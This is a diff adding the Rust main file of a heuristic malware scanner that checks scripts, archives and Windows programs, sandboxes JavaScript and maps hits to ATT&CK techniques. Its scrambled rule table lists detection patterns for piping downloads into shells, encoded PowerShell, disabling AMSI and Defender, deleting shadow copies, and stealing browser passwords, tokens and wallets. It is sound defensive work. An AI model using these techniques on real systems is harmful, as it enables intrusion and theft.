@@ -1,0 +1,1352 @@
+//! fangscan: fast heuristic malware triage. Rust walks and checks every file in parallel; suspicious
+//! JavaScript is then run inside a Rhino sandbox on the JVM (jsbox/JsBox.java), so obfuscated payloads
+//! reveal what they actually do instead of hiding behind eval and char codes.
+
+mod archive;
+mod local;
+mod program;
+mod unhide;
+
+use std::env;
+use std::ffi::OsString;
+use std::fs;
+use std::io::{Read, Write};
+use std::path::{Path, PathBuf};
+use std::process::{Command, Stdio};
+use std::sync::{Condvar, Mutex, OnceLock};
+use std::sync::atomic::{AtomicBool, AtomicU64, AtomicUsize, Ordering::Relaxed};
+use std::thread;
+use std::time::{Duration, Instant};
+use unhide::{Lang, unhide};
+
+/// (lowercase pattern, weight, meaning, MITRE ATT&CK technique or ""). Matched against script text and sandbox traces.
+type Rule = (&'static str, u32, &'static str, &'static str);
+const RULE_TABLE: &[Rule] = &[
+    ("wscript.shell", 3, "runs shell commands (WScript.Shell)", "T1059"),
+    ("shell.application", 3, "launches programs (Shell.Application)", "T1059"),
+    ("adodb.stream", 3, "writes binary files (ADODB.Stream)", "T1105"),
+    ("scripting.filesystemobject", 2, "file system access (FileSystemObject)", ""),
+    // The Windows component, not the XMLHttpRequest every web page has.
+    ("msxml2.xmlhttp", 2, "downloads over HTTP (XMLHTTP)", "T1105"),
+    ("msxml2.serverxmlhttp", 2, "downloads over HTTP (XMLHTTP)", "T1105"),
+    ("microsoft.xmlhttp", 2, "downloads over HTTP (XMLHTTP)", "T1105"),
+    ("winhttp", 2, "downloads over HTTP (WinHttp)", "T1105"),
+    ("activexobject", 0, "creates COM objects", "T1559.001"), // old browser fallbacks do too
+    ("powershell", 2, "starts PowerShell", "T1059.001"),
+    ("-encodedcommand", 3, "encoded PowerShell command", "T1027.010"),
+    (" -enc ", 3, "encoded PowerShell command", "T1027.010"),
+    ("frombase64string", 2, "decodes a base64 payload", "T1140"),
+    ("net.webclient", 3, "PowerShell web download", "T1105"),
+    ("invoke-webrequest", 2, "PowerShell web download", "T1105"),
+    ("invoke-expression", 2, "runs a string as PowerShell code", "T1059.001"),
+    ("iex(", 2, "runs a string as PowerShell code", "T1059.001"),
+    ("iex (", 2, "runs a string as PowerShell code", "T1059.001"),
+    ("| iex", 2, "runs a string as PowerShell code", "T1059.001"),
+    ("start-bitstransfer", 2, "PowerShell web download", "T1197"),
+    ("invoke-restmethod", 2, "PowerShell web download", "T1105"),
+    // Worth showing, but installers do it too.
+    ("-w hidden", 0, "runs in a hidden window", "T1564.003"),
+    ("-windowstyle hidden", 0, "runs in a hidden window", "T1564.003"),
+    ("amsiutils", 5, "switches off antivirus checks (AMSI)", "T1562.001"),
+    ("amsiinitfailed", 5, "switches off antivirus checks (AMSI)", "T1562.001"),
+    ("-exclusionpath", 3, "tells Defender to skip files", "T1562.001"),
+    ("-disablerealtimemonitoring", 5, "switches off Defender", "T1562.001"),
+    ("virtualalloc", 2, "puts code straight into memory", "T1055"),
+    ("createremotethread", 2, "puts code straight into memory", "T1055"),
+    ("[reflection.assembly]::load(", 3, "loads a program from memory", "T1620"),
+    ("certutil", 3, "certutil (LOLBin used to download/decode)", "T1105"),
+    ("bitsadmin", 3, "bitsadmin (LOLBin used to download)", "T1197"),
+    ("mshta", 3, "mshta (LOLBin that runs HTA scripts)", "T1218.005"),
+    ("regsvr32", 3, "regsvr32 (LOLBin that loads DLLs)", "T1218.010"),
+    ("rundll32", 3, "rundll32 (LOLBin that loads DLLs)", "T1218.011"),
+    ("currentversion\\run", 3, "persistence via registry Run key", "T1547.001"),
+    ("schtasks", 2, "persistence via scheduled task", "T1053.005"),
+    ("delete shadows", 5, "deletes shadow copies (ransomware)", "T1490"),
+    ("child_process", 1, "loads Node's module for starting programs", ""),
+    // The sandbox trace always spells a call this way, however the script got hold of it.
+    ("child_process\").exec", 3, "starts programs (Node child_process)", "T1059"),
+    ("child_process\").spawn", 3, "starts programs (Node child_process)", "T1059"),
+    ("child_process').exec", 3, "starts programs (Node child_process)", "T1059"),
+    ("child_process').spawn", 3, "starts programs (Node child_process)", "T1059"),
+    ("| sh'", 3, "pipes a download into a shell", "T1059.004"),
+    ("| sh\"", 3, "pipes a download into a shell", "T1059.004"),
+    ("| bash", 3, "pipes a download into a shell", "T1059.004"),
+    ("local storage\\leveldb", 3, "reads browser/Discord token storage", "T1528"),
+    ("login data", 2, "reads saved browser passwords", "T1555.003"),
+    ("wallet.dat", 3, "reads a crypto wallet", "T1005"),
+    ("clipboard.read", 1, "reads the clipboard", "T1115"),
+    ("mediadevices.getusermedia", 1, "uses the camera or microphone", "T1125"),
+    ("getdisplaymedia", 1, "records the screen", "T1113"),
+    ("discord.com/api/webhooks", 2, "sends data to a Discord webhook", "T1567.004"),
+    ("discordapp.com/api/webhooks", 2, "sends data to a Discord webhook", "T1567.004"),
+    ("eval(", 1, "evaluates dynamic code", "T1027"),
+    ("new function(", 1, "builds code from strings", "T1027"),
+    ("string.fromcharcode", 1, "builds strings from char codes (obfuscation)", "T1027"),
+    ("unescape(", 1, "decodes escaped strings (obfuscation)", "T1027"),
+    ("@cc_on", 1, "hides code in JScript conditional comments", "T1027"),
+    ("atob(", 1, "decodes base64 (obfuscation)", "T1140"),
+    // Written by the JVM sandbox when the script reads machine details or stalls.
+    ("env-probe:", 1, "checks whether it runs in a VM or sandbox", "T1497.001"),
+    ("long-sleep:", 2, "sleeps to outlast sandbox timeouts", "T1497.003"),
+    ("vboxservice", 2, ANTI_VM, "T1497.001"),
+    ("vboxtray", 2, ANTI_VM, "T1497.001"),
+    ("vmtoolsd", 2, ANTI_VM, "T1497.001"),
+    ("virtualbox", 2, ANTI_VM, "T1497.001"),
+    ("vmware", 2, ANTI_VM, "T1497.001"),
+    ("qemu", 2, ANTI_VM, "T1497.001"),
+    ("sbiedll", 2, ANTI_VM, "T1497.001"),
+    ("wdagutilityaccount", 2, ANTI_VM, "T1497.001"),
+    ("wireshark", 2, ANTI_VM, "T1497.001"),
+    ("procmon", 2, ANTI_VM, "T1497.001"),
+    ("x64dbg", 2, ANTI_VM, "T1497.001"),
+    ("ollydbg", 2, ANTI_VM, "T1497.001"),
+    ("navigator.webdriver", 2, ANTI_VM, "T1497.001"),
+];
+/// The rules are stored scrambled: in the open, every copy of fangscan would look like the malware it describes.
+fn rules() -> &'static [Rule] {
+    static SCRAMBLED: [u8; table_size(RULE_TABLE)] = scramble(RULE_TABLE);
+    static RULES: OnceLock<Vec<Rule>> = OnceLock::new();
+    RULES.get_or_init(|| unscramble(&SCRAMBLED))
+}
+
+const KEY: u8 = 0xA5;
+
+/// Bytes the scrambled table takes: per rule its weight, and three texts that each end with a zero.
+const fn table_size(table: &[Rule]) -> usize {
+    let (mut size, mut i) = (0, 0);
+    while i < table.len() {
+        size += 4 + table[i].0.len() + table[i].2.len() + table[i].3.len();
+        i += 1;
+    }
+    size
+}
+
+/// Runs while compiling, so the readable table never reaches the program.
+const fn scramble<const N: usize>(table: &[Rule]) -> [u8; N] {
+    let mut out = [KEY; N];
+    let (mut at, mut i) = (0, 0);
+    while i < table.len() {
+        out[at] = table[i].1 as u8 ^ KEY;
+        at += 1;
+        let texts = [table[i].0.as_bytes(), table[i].2.as_bytes(), table[i].3.as_bytes()];
+        let mut t = 0;
+        while t < 3 {
+            let mut c = 0;
+            while c < texts[t].len() {
+                out[at] = texts[t][c] ^ KEY;
+                at += 1;
+                c += 1;
+            }
+            at += 1;
+            t += 1;
+        }
+        i += 1;
+    }
+    out
+}
+
+fn unscramble(table: &[u8]) -> Vec<Rule> {
+    let plain: &'static [u8] = table.iter().map(|b| b ^ KEY).collect::<Vec<u8>>().leak();
+    let (mut rules, mut rest) = (Vec::new(), plain);
+    while let Some((&weight, texts)) = rest.split_first() {
+        let mut parts = texts.splitn(4, |&b| b == 0);
+        let mut text = || std::str::from_utf8(parts.next().unwrap()).unwrap();
+        rules.push((text(), weight.into(), text(), text()));
+        rest = parts.next().unwrap();
+    }
+    rules
+}
+
+/// The ATT&CK techniques fangscan recognises, and the plain-English step of an attack each one is ("" = none).
+const TECHNIQUES: &[(&str, &str, &str)] = &[
+    ("T1036.002", "Masquerading: Right-to-Left Override", "disguises itself"),
+    ("T1036.007", "Masquerading: Double File Extension", "disguises itself"),
+    ("T1036.008", "Masquerading: Masquerade File Type", "disguises itself"),
+    ("T1027", "Obfuscated Files or Information", "hides its code"),
+    ("T1027.010", "Obfuscated Files or Information: Command Obfuscation", "hides its code"),
+    ("T1027.001", "Obfuscated Files or Information: Binary Padding", "hides its code"),
+    ("T1027.002", "Obfuscated Files or Information: Software Packing", "hides its code"),
+    ("T1553.002", "Subvert Trust Controls: Code Signing", "fakes a signature"),
+    ("T1056.001", "Input Capture: Keylogging", "records typing"),
+    ("T1567", "Exfiltration Over Web Service", "sends data out"),
+    ("T1486", "Data Encrypted for Impact", "encrypts files"),
+    ("T1496", "Resource Hijacking", "mines cryptocurrency"),
+    ("T1027.009", "Obfuscated Files or Information: Embedded Payloads", "hides its code"),
+    ("T1027.013", "Obfuscated Files or Information: Encrypted/Encoded File", "hides its code"),
+    ("T1140", "Deobfuscate/Decode Files or Information", "hides its code"),
+    ("T1564.003", "Hide Artifacts: Hidden Window", "hides from view"),
+    ("T1562.001", "Impair Defenses: Disable or Modify Tools", "switches off protection"),
+    ("T1055", "Process Injection", "runs from memory"),
+    ("T1620", "Reflective Code Loading", "runs from memory"),
+    ("T1497", "Virtualization/Sandbox Evasion", "checks for a sandbox"),
+    ("T1497.001", "Virtualization/Sandbox Evasion: System Checks", "checks for a sandbox"),
+    ("T1497.003", "Virtualization/Sandbox Evasion: Time Based Evasion", "waits out the sandbox"),
+    ("T1105", "Ingress Tool Transfer", "downloads files"),
+    ("T1197", "BITS Jobs", "downloads files"),
+    ("T1559.001", "Inter-Process Communication: Component Object Model", ""),
+    ("T1059", "Command and Scripting Interpreter", "runs commands"),
+    ("T1059.001", "Command and Scripting Interpreter: PowerShell", "runs commands"),
+    ("T1059.004", "Command and Scripting Interpreter: Unix Shell", "runs commands"),
+    ("T1218.005", "System Binary Proxy Execution: Mshta", "runs commands"),
+    ("T1218.010", "System Binary Proxy Execution: Regsvr32", "runs commands"),
+    ("T1218.011", "System Binary Proxy Execution: Rundll32", "runs commands"),
+    ("T1547.001", "Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder", "survives restarts"),
+    ("T1053.005", "Scheduled Task/Job: Scheduled Task", "survives restarts"),
+    ("T1555.003", "Credentials from Password Stores: Credentials from Web Browsers", "steals passwords"),
+    ("T1528", "Steal Application Access Token", "steals passwords"),
+    ("T1005", "Data from Local System", "steals files"),
+    ("T1567.004", "Exfiltration Over Web Service: Exfiltration Over Webhook", "sends data out"),
+    ("T1041", "Exfiltration Over C2 Channel", "sends data out"),
+    ("T1115", "Clipboard Data", "spies on you"),
+    ("T1125", "Video Capture", "spies on you"),
+    ("T1113", "Screen Capture", "spies on you"),
+    ("T1490", "Inhibit System Recovery", "destroys backups"),
+];
+/// Sandbox giveaways JsBox can switch on one at a time, and what to call them in a report.
+const TRAITS: &[(&str, &str)] = &[
+    ("model", "VM hardware model (VirtualBox)"),
+    ("cpu", "a single CPU core"),
+    ("memory", "only 2 GB of memory"),
+    ("names", "a sandbox-style user, computer or file name"),
+    ("uptime", "a computer that started minutes ago"),
+    ("automation", "a browser driven by a robot"),
+    ("clock", "a sleep that ends early"),
+    ("disk", "a small disk"),
+    ("screen", "a small screen"),
+    ("tools", "VM or analysis programs running"),
+    ("user", "nobody moving the mouse"),
+];
+const ANTI_VM: &str = "looks for VMs, sandboxes or analysis tools";
+const EVASIVE: &str = "[sandbox] evasive: only acts when it thinks it is on a real PC";
+const SCRIPT_EXTS: &[&str] = &[
+    "js", "mjs", "cjs", "jse", "vbs", "vbe", "wsf", "hta", "ps1", "psm1", "bat", "cmd", "html", "htm", "svg",
+];
+const JS_EXTS: &[&str] = &["js", "mjs", "cjs"];
+/// Windows programs, checked by program.rs.
+const PROGRAM_EXTS: &[&str] = &["exe", "dll", "scr", "com", "pif", "cpl"];
+/// Files whose hidden words unhide.rs can restore, by the language they are written in.
+const POWERSHELL_EXTS: &[&str] = &["ps1", "psm1", "bat", "cmd"];
+const VBSCRIPT_EXTS: &[&str] = &["vbs", "hta", "wsf"];
+/// Web code, where minified bundles full of odd words are normal.
+const WEB_EXTS: &[&str] = &["js", "mjs", "cjs", "html", "htm", "svg"];
+/// JS that talks to Windows itself always goes to the sandbox: spelling every other word backwards won't dodge it.
+/// Private data in the sandbox is its own name ("document.cookie"), so it can be recognised wherever a script sends it.
+const SECRETS: &[&str] = &["document.cookie", "localstorage", "sessionstorage", "navigator.clipboard", "process.env", "readfilesync(", "readfile("];
+const STEALS: &Rule = &("", 5, "sends your private data out", "T1041");
+/// Calls that reach the network, as the sandbox trace spells them.
+const NETWORK: &[&str] = &[
+    "fetch(", "websocket(", "sendbeacon(", "eventsource(", "importscripts(", "xmlhttp", "winhttp", "new image(", "(\"img\").src",
+    "(\"script\").src", "(\"iframe\").src", ".submit(", "require(\"http", "require(\"node:http", "require(\"net", "require(\"dns",
+    "require(\"axios", "require(\"ws", "require(\"node-fetch", "require(\"request", "require(\"got", "require(\"undici",
+];
+/// What a script had its hands on, from the calls it made.
+const TOUCHES: &[(&str, &str)] = &[
+    ("document.cookie", "cookies"), ("localstorage", "saved website data"), ("sessionstorage", "saved website data"),
+    ("indexeddb", "saved website data"), ("clipboard", "the clipboard"), ("mediadevices", "camera or microphone"),
+    ("geolocation", "your location"), ("require(\"fs", "files"), ("require(\"node:fs", "files"), ("filesystemobject", "files"),
+    ("adodb.stream", "files"), ("child_process", "other programs"), ("wscript.shell", "other programs"),
+    ("shell.application", "other programs"), ("regread", "the registry"), ("regwrite", "the registry"),
+    ("winmgmts", "system details"), ("require(\"os", "system details"), ("process.env", "environment variables"),
+    ("innerhtml", "page content"), ("document.write", "page content"), ("createelement(", "page content"),
+    ("navigator.useragent", "browser details"), ("navigator.plugins", "browser details"), ("screen.", "screen size"),
+    ("getcontext(", "canvas drawing"), ("getparameter(", "graphics card details"), ("webassembly.", "WebAssembly"),
+    ("serviceworker", "background service worker"), ("getbattery", "battery"),
+];
+const WINDOWS_API: &[&str] = &["activexobject", "wscript.", "getobject("];
+/// Extensions people open without a second thought.
+const LURE_EXTS: &[&str] = &[
+    "pdf", "doc", "docx", "xls", "xlsx", "ppt", "pptx", "txt", "rtf", "csv", "jpg", "jpeg", "png", "gif", "bmp",
+    "mp3", "mp4", "avi", "mov", "wav",
+];
+/// Extensions Windows runs on double-click.
+const RUNNABLE_EXTS: &[&str] = &[
+    "exe", "scr", "com", "pif", "bat", "cmd", "js", "jse", "vbs", "vbe", "wsf", "hta", "ps1", "lnk", "msi", "jar",
+];
+const MAX_READ: u64 = 16 << 20;
+const HEADER: u64 = 4096;
+/// Bigger modern scripts are app bundles, which would take minutes to rewrite.
+const MAX_CONVERT: usize = 512 << 10;
+/// Rewriting takes seconds per script. In bigger scans, such as a whole drive, only scripts with a clear sign get it.
+const THOROUGH: usize = 2000;
+static BIG_SCAN: AtomicBool = AtomicBool::new(false);
+const SANDBOX_TIMEOUT: Duration = Duration::from_secs(20);
+const SUSPICIOUS: u32 = 3;
+const MALWARE: u32 = 5;
+
+#[derive(Default)]
+struct Finding {
+    path: PathBuf,
+    /// Which file inside the ZIP at `path`: "bad.js", or "inner.zip > bad.js". Empty if it is the file itself.
+    inside: String,
+    score: u32,
+    /// (weight, meaning, ATT&CK technique or "")
+    reasons: Vec<(u32, String, &'static str)>,
+    evidence: Vec<String>,
+    /// What the script did on the "real PC", in order: (step, the trace line that shows it).
+    chain: Vec<(&'static str, String)>,
+    /// Sandbox giveaways that make the script play dead.
+    triggers: Vec<&'static str>,
+    /// Web addresses, defanged.
+    indicators: Vec<String>,
+    /// Network calls the script made in the sandbox, with what it sent.
+    network: Vec<String>,
+    touched: Vec<&'static str>,
+}
+
+impl Finding {
+    fn add(&mut self, weight: u32, why: &str, technique: &'static str) {
+        self.reasons.push((weight, why.into(), technique));
+        self.score += weight;
+    }
+
+    /// Where it is. Windows names can't contain ">", so this is never mistaken for a plain path.
+    fn place(&self) -> String {
+        let path = self.path.display();
+        if self.inside.is_empty() { path.to_string() } else { format!("{path} > {}", self.inside) }
+    }
+
+    fn techniques(&self) -> Vec<&'static str> {
+        let mut ids: Vec<_> = self.reasons.iter().map(|r| r.2).filter(|t| !t.is_empty()).collect();
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    }
+}
+
+fn usage() -> ! {
+    eprintln!("usage: fangscan [--html report.html] <file-or-folder>...\n       fangscan --quarantine <file>... | --allow <file>... | --restore <id>... | --list-quarantine\nexit code: 0 nothing flagged, 1 something flagged, 2 error");
+    std::process::exit(2);
+}
+
+/// The commands that act on files instead of scanning them. Prints one line per file, and returns whether all went well.
+fn manage(command: &str, items: &[OsString]) -> bool {
+    let Some(home) = local::folder() else { return false };
+    if command == "--list-quarantine" {
+        for (id, path) in local::quarantined(&home) {
+            println!("{id}  {path}");
+        }
+        return true;
+    }
+    let mut ok = !items.is_empty();
+    for item in items {
+        let done = match command {
+            "--quarantine" => local::quarantine(&home, Path::new(item)),
+            "--allow" => local::allow(&home, Path::new(item)),
+            _ => local::restore(&home, &item.to_string_lossy()),
+        };
+        match done {
+            Ok(line) => println!("{line}"),
+            Err(e) => {
+                println!("failed {}: {e}", item.to_string_lossy());
+                ok = false;
+            }
+        }
+    }
+    ok
+}
+
+fn main() {
+    let all: Vec<OsString> = env::args_os().skip(1).collect();
+    if let Some(command) = all.first().and_then(|a| a.to_str()).filter(|a| ["--quarantine", "--allow", "--restore", "--list-quarantine"].contains(a)) {
+        std::process::exit(if manage(command, &all[1..]) { 0 } else { 2 });
+    }
+    let mut roots = Vec::new();
+    let mut html = None;
+    let mut args = env::args_os().skip(1);
+    while let Some(arg) = args.next() {
+        if arg == "--html" {
+            html = Some(PathBuf::from(args.next().unwrap_or_else(|| usage())));
+        } else {
+            roots.push(PathBuf::from(arg));
+        }
+    }
+    if roots.is_empty() {
+        usage();
+    }
+    // A mistyped path must not come back as "0 files, nothing found".
+    let missing: Vec<&PathBuf> = roots.iter().filter(|r| fs::symlink_metadata(r).is_err()).collect();
+    for root in &missing {
+        eprintln!("can't read {}", root.display());
+    }
+    if missing.len() == roots.len() {
+        std::process::exit(2);
+    }
+    let start = Instant::now();
+    let mut files = Vec::new();
+    for root in &roots {
+        walk(root, &mut files);
+    }
+    BIG_SCAN.store(files.len() > THOROUGH, Relaxed);
+    let sandbox = sandbox().is_some();
+    if !sandbox {
+        eprintln!("warning: JS sandbox not found (needs Java), JavaScript gets static checks only");
+    }
+
+    let next = AtomicUsize::new(0);
+    let bytes = AtomicU64::new(0);
+    let found = Mutex::new(Vec::new());
+    let workers = thread::available_parallelism().map_or(4, |n| n.get());
+    thread::scope(|s| {
+        for _ in 0..workers {
+            s.spawn(|| {
+                while let Some(path) = files.get(next.fetch_add(1, Relaxed)) {
+                    let mut hits: Vec<Finding> = scan_file(path, sandbox, &bytes).into_iter().collect();
+                    if is_zip(&path.to_string_lossy()) {
+                        hits.extend(scan_zip(path, sandbox, &bytes));
+                    }
+                    hits.retain(|f| f.score >= SUSPICIOUS);
+                    // The list of known malware is stronger than the list of allowed files.
+                    if !hits.is_empty() && !hits.iter().any(|f| f.reasons.iter().any(|r| r.1 == KNOWN)) && local::lists().allows(path) {
+                        hits.clear();
+                    }
+                    found.lock().unwrap().extend(hits);
+                }
+            });
+        }
+    });
+
+    let mut found = found.into_inner().unwrap();
+    found.sort_by(|a, b| b.score.cmp(&a.score));
+    for f in &found {
+        let verdict = if f.score >= MALWARE { "LIKELY MALWARE" } else { "SUSPICIOUS" };
+        println!("\n{verdict}  score {}  {}", f.score, f.place());
+        for (weight, why, _) in &f.reasons {
+            println!("    +{weight} {why}");
+        }
+        for line in &f.evidence {
+            println!("      > {line}");
+        }
+        for (title, items) in [
+            ("steps", f.chain.iter().map(|c| c.0).collect::<Vec<_>>().join(" > ")),
+            ("plays dead on", f.triggers.join(", ")),
+            ("ATT&CK", f.techniques().join(", ")),
+            ("contacts", f.indicators.join(", ")),
+            ("touched", f.touched.join(", ")),
+        ] {
+            if !items.is_empty() {
+                println!("    {title}: {items}");
+            }
+        }
+    }
+    let malware = found.iter().filter(|f| f.score >= MALWARE).count();
+    let (bytes, elapsed) = (bytes.load(Relaxed), start.elapsed());
+    println!(
+        "\n{} files, {:.1} MB in {:.2?}: {} likely malware, {} suspicious",
+        files.len(),
+        bytes as f64 / 1e6,
+        elapsed,
+        malware,
+        found.len() - malware
+    );
+    if let Some(out) = html {
+        if let Err(e) = fs::write(&out, dashboard(&roots, files.len(), bytes, elapsed, &found)) {
+            eprintln!("can't write {}: {e}", out.display());
+            std::process::exit(2);
+        }
+        println!("dashboard: {}", out.display());
+    }
+    // Exit codes, as virus scanners use them: 0 nothing flagged, 1 something flagged, 2 error.
+    let _ = std::io::stdout().flush();
+    std::process::exit(if found.is_empty() { 0 } else { 1 });
+}
+
+/// The HTML dashboard with this scan's results embedded as JSON.
+fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, found: &[Finding]) -> String {
+    let list = |items: Vec<String>| format!("[{}]", items.join(","));
+    let findings = found
+        .iter()
+        .map(|f| {
+            format!(
+                r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{}}}"#,
+                json_str(&f.path.display().to_string()),
+                json_str(&f.inside),
+                f.score,
+                list(f.reasons.iter().map(|(w, why, _)| format!("[{w},{}]", json_str(why))).collect()),
+                list(f.evidence.iter().map(|e| json_str(e)).collect()),
+                list(f.chain.iter().map(|(step, line)| format!("[{},{}]", json_str(step), json_str(line))).collect()),
+                list(f.triggers.iter().map(|t| json_str(t)).collect()),
+                list(f.techniques().iter().map(|t| json_str(t)).collect()),
+                list(f.indicators.iter().map(|i| json_str(i)).collect()),
+                list(f.network.iter().map(|n| json_str(n)).collect()),
+                list(f.touched.iter().map(|t| json_str(t)).collect()),
+            )
+        })
+        .collect();
+    let generated = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map_or(0, |d| d.as_secs());
+    let data = format!(
+        r#"{{"roots":{},"files":{files},"bytes":{bytes},"seconds":{:.2},"generated":{generated},"malware":{MALWARE},"evasive":{},"techniques":{{{}}},"findings":{}}}"#,
+        list(roots.iter().map(|r| json_str(&r.display().to_string())).collect()),
+        elapsed.as_secs_f64(),
+        json_str(EVASIVE),
+        TECHNIQUES.iter().map(|(id, name, _)| format!("{}:{}", json_str(id), json_str(name))).collect::<Vec<_>>().join(","),
+        list(findings),
+    );
+    include_str!("dashboard.html").replacen("__FANGSCAN_DATA__", &data, 1)
+}
+
+/// A JSON string literal that is also safe inside an HTML <script> block: no "<", so no "</script>".
+fn json_str(s: &str) -> String {
+    let mut out = String::with_capacity(s.len() + 2);
+    out.push('"');
+    for c in s.chars() {
+        match c {
+            '"' => out.push_str("\\\""),
+            '\\' => out.push_str("\\\\"),
+            '<' => out.push_str("\\u003c"),
+            c if (c as u32) < 0x20 || c == '\u{2028}' || c == '\u{2029}' => {
+                out.push_str(&format!("\\u{:04x}", c as u32))
+            }
+            c => out.push(c),
+        }
+    }
+    out.push('"');
+    out
+}
+
+/// Every regular file under `root`; symlinks and junctions are skipped so loops can't trap the walk.
+fn walk(root: &Path, out: &mut Vec<PathBuf>) {
+    let mut stack = vec![root.to_path_buf()];
+    while let Some(path) = stack.pop() {
+        let Ok(meta) = fs::symlink_metadata(&path) else { continue };
+        if meta.is_dir() {
+            if let Ok(entries) = fs::read_dir(&path) {
+                stack.extend(entries.flatten().map(|e| e.path()));
+            }
+        } else if meta.is_file() {
+            out.push(path);
+        }
+    }
+}
+
+/// How many ZIPs inside each other are opened, unless settings.txt says otherwise (10 at most).
+const ZIP_DEPTH: usize = 3;
+/// What may be unpacked from one ZIP: per file, and in total with the ZIPs in it. Bigger files get name checks only.
+const MAX_ENTRY: usize = 64 << 20;
+const MAX_UNPACKED: u64 = 512 << 20;
+
+fn is_zip(name: &str) -> bool {
+    name.to_ascii_lowercase().ends_with(".zip")
+}
+
+/// Everything suspicious inside a ZIP.
+fn scan_zip(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Vec<Finding> {
+    static COUNT: AtomicUsize = AtomicUsize::new(0);
+    let dir = env::temp_dir().join(format!("fangscan-zip-{}-{}", std::process::id(), COUNT.fetch_add(1, Relaxed)));
+    static DEPTH: OnceLock<usize> = OnceLock::new();
+    let max_depth = *DEPTH.get_or_init(|| local::setting("zip-depth", ZIP_DEPTH).min(10));
+    if max_depth == 0 {
+        return Vec::new();
+    }
+    let mut z = Unzip { dir, max_depth, too_deep: false, files: 0, budget: MAX_UNPACKED, sandbox, bytes, found: Vec::new() };
+    if fs::create_dir(&z.dir).is_err() {
+        return Vec::new();
+    }
+    z.scan(path, "", 1);
+    let _ = fs::remove_dir_all(&z.dir);
+    for f in &mut z.found {
+        f.path = path.to_path_buf();
+    }
+    z.found.sort_by(|a, b| b.score.cmp(&a.score));
+    z.found.truncate(50);
+    z.found
+}
+
+struct Unzip<'a> {
+    /// The few files that Windows or Java must read themselves are unpacked here, one at a time and under a number
+    /// instead of their name, so a double-click can't start one.
+    dir: PathBuf,
+    max_depth: usize,
+    too_deep: bool,
+    files: usize,
+    budget: u64,
+    sandbox: bool,
+    bytes: &'a AtomicU64,
+    found: Vec<Finding>,
+}
+
+impl Unzip<'_> {
+    fn scan(&mut self, zip: &Path, prefix: &str, depth: usize) {
+        let Ok(mut file) = fs::File::open(zip) else { return };
+        let mut entries = archive::entries(&mut file).unwrap_or_default();
+        entries.retain(|e| !e.name.ends_with('\\'));
+        let alone = entries.len() == 1;
+        let mut locked = Vec::new();
+        for entry in &entries {
+            // Windows drops dots and spaces at the end of a name when it unpacks.
+            let name = entry.name.rsplit('\\').next().unwrap_or("").trim_end_matches(['.', ' ']);
+            let ext = name.rsplit_once('.').map_or(String::new(), |(_, e)| e.to_ascii_lowercase());
+            let runs = [PROGRAM_EXTS, RUNNABLE_EXTS, SCRIPT_EXTS].iter().any(|e| e.contains(&ext.as_str()));
+            let lure = LURE_EXTS.contains(&ext.as_str());
+            if !runs && !lure && !is_zip(name) {
+                continue;
+            }
+            if entry.locked && runs && !matches!(ext.as_str(), "html" | "htm" | "svg") {
+                locked.push(format!("inside: {}", entry.name));
+            }
+            // Documents and pictures only get their start checked, unless there are hashes to compare.
+            let max = if lure && local::lists().bad.is_empty() { HEADER as usize } else { MAX_ENTRY };
+            let fits = entry.size <= max as u64 || lure;
+            let data = if fits && self.budget > 0 { archive::read(&mut file, entry, max) } else { None }.unwrap_or_default();
+            self.budget = self.budget.saturating_sub(data.len() as u64);
+
+            self.files += 1;
+            let copy = self.dir.join(self.files.to_string());
+            let mut hit = scan_as(&copy, Some(&data), name, self.sandbox, self.bytes);
+            if let Some(f) = &mut hit {
+                f.inside = format!("{prefix}{}", entry.name);
+                if alone && (SCRIPT_EXTS.contains(&ext.as_str()) || ext == "lnk") {
+                    f.add(2, "the only file in its ZIP, a common mail trick", "");
+                }
+                if entry.name.split('\\').any(|part| part == "..") {
+                    f.add(3, "tries to unpack outside its folder", "");
+                }
+            }
+            self.found.extend(hit.filter(|f| f.score >= SUSPICIOUS));
+            if is_zip(name) && depth < self.max_depth && fs::write(&copy, &data).is_ok() {
+                self.scan(&copy, &format!("{prefix}{} > ", entry.name), depth + 1);
+            }
+            let _ = fs::remove_file(&copy);
+            // Not opening it must not mean not mentioning it. With a low limit set by the user, this would be normal.
+            if is_zip(name) && depth >= self.max_depth && depth >= ZIP_DEPTH && !self.too_deep {
+                self.too_deep = true;
+                let mut f = Finding { inside: format!("{prefix}{}", entry.name), ..Finding::default() };
+                f.add(3, "more ZIPs inside each other than fangscan opens", "T1027");
+                self.found.push(f);
+            }
+        }
+        if !locked.is_empty() {
+            let mut f = Finding { inside: prefix.trim_end_matches(" > ").to_string(), ..Finding::default() };
+            f.add(3, "locked with a password, with a program or script inside", "T1027.013");
+            locked.truncate(8);
+            f.evidence = locked;
+            self.found.push(f);
+        }
+    }
+}
+
+/// Windows' error when an antivirus refuses access to a file.
+fn is_infected(e: &std::io::Error) -> bool {
+    matches!(e.raw_os_error(), Some(225 | 226))
+}
+
+const KNOWN: &str = "on your list of known malware";
+const BLOCKED: &str = "blocked by your antivirus as malware";
+
+fn scan_file(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Option<Finding> {
+    scan_as(path, None, &path.file_name()?.to_string_lossy(), sandbox, bytes)
+}
+
+/// Checks a file called `file_name`: the one at `path`, or `data`, which is only written to `path` if something else has
+/// to read it.
+fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, bytes: &AtomicU64) -> Option<Finding> {
+    let name = file_name.to_lowercase();
+    let parts: Vec<&str> = name.split('.').collect();
+    let ext = if parts.len() > 1 { parts[parts.len() - 1] } else { "" };
+    let prev = if parts.len() > 2 { parts[parts.len() - 2] } else { "" };
+
+    // Only scripts are read whole; for anything else the header is all the rules look at.
+    let limit = if SCRIPT_EXTS.contains(&ext) { MAX_READ } else { HEADER };
+    let mut buf = Vec::new();
+    let mut f = Finding { path: path.to_path_buf(), ..Finding::default() };
+    if let Some(d) = data {
+        buf.extend_from_slice(&d[..d.len().min(limit as usize)]);
+    } else if let Err(e) = fs::File::open(path).and_then(|f| f.take(limit).read_to_end(&mut buf)) {
+        f.add(5, BLOCKED, "");
+        return is_infected(&e).then_some(f);
+    }
+    // Writes `data` out. False if the antivirus objected, or took the file away right after.
+    let allowed = || match data.map(|d| fs::write(path, d)) {
+        None => true,
